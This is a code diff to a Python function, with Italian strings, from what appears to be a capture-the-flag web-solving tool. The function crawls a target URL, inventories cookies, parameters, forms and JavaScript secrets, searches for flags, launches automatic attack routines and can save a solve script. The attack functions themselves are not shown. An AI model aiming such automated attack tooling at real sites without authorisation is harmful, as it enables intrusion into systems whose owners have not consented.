+    """Analizza l'URL per TIPOLOGIA: discovery (crawl) -> inventario degli input
+    -> attacchi per tecnica su tutto l'inventario. Niente logica per challenge."""
     url = url if url is not None else ask("URL: ")
     if not re.match(r'^https?://', url):
         url = "http://" + url
     _cj.clear()
-    s, h, b, el = http(url, note="pagina principale")
-    if s is None:
-        print(f"[-] richiesta fallita: {b}")
+    print(f"\n=== {url}  (discovery...)")
+    pages, flags, frags = crawl(url)
+    if not pages:
+        print("[-] nessuna risposta dall'host (prova http/https, o la challenge e' spenta)")
         return
-    jsinfo = _scan_js(url, b)
+    root = pages[0]
+    inv = inventory(pages)
+    srv = root["headers"].get("Server", "")
+    print(f"[{root['status']}] pagine visitate: {len(pages)}" + (f" | {srv}" if srv else ""))
+    print(f"cookie: {len(inv['cookies'])} | param: {len(inv['params'])} | "
+          f"form: {len(inv['forms'])} | cookie-JS: {len(inv['jsck'])} | "
+          f"segreti-JS: {len(inv['jshits'])}")
 
-    nforms = len(re.findall(r'<form\b', b, re.I))
-    ncom = len(re.findall(r'<!--', b))
-    print(f"\n=== {url}")
-    print(f"[{s}] {len(b)} byte {el:.2f}s"
-          + (f" | {h['Server']}" if "Server" in h else ""))
-    print(f"cookie: {len(_cj)} | form: {nforms} | commenti: {ncom} | js: {len(jsinfo)}")
-    if s == 404:
-        print("  [!] 404 su '/': la flag e' a un path/metodo preciso (vedi la consegna)"
-              " -> prova lo spider o robots.txt qui sotto")
-    elif s in (502, 503):
-        print("  [!] server non raggiungibile (502/503): challenge spenta?")
+    if flags:
+        print(f"\n  [FLAG] trovata nel contenuto: {', '.join(flags)}")
+    else:
+        if frags:
+            print("\n  [~] possibile flag spezzata (uniscili): " + "  ".join(frags))
+        print()
+        _auto_solve(url, inv, set(flags))
 
-    scen = _build_scenarios(url, s, h, b, jsinfo)
-    print("\n== SCENARI (dal piu' probabile) ==")
-    for i, sc in enumerate(scen, 1):
-        print(f"\n[{i}] {sc['nome']}" + (" [auto]" if sc["auto"] else "")
-              + f" — {sc['perche']}")
-        for p in sc["passi"]:
-            print(f"     - {p}")
+    _guida(url, inv, frags)
 
     if not sys.stdin.isatty():
-        print()
-        _auto_solve(url, s, h, b)
         return
-
     while True:
-        c = ask("\nnumero=prova lo scenario in auto | a=prova tutto | s=salva solve.sh | 0=esci > ")
+        c = ask("\na=riprova attacchi | s=salva solve.sh | t=mostra comandi curl | 0=esci > ")
         if c in ("0", ""):
             break
         if c == "a":
-            _auto_solve(url, s, h, b)
-            continue
-        if c == "s":
+            _auto_solve(url, inv, set())
+        elif c == "s":
             save_script()
-            continue
-        if c.isdigit() and 1 <= int(c) <= len(scen):
-            sc = scen[int(c) - 1]
-            print()
-            if sc["auto"]:
-                try:
-                    sc["auto"]()
-                except (KeyboardInterrupt, EOFError):
-                    print("\n(interrotto)")
-            else:
-                print("  scenario manuale: segui i passi qui sopra")
+        elif c == "t":
+            dump_trace()
         else:
             print("scelta non valida")
 
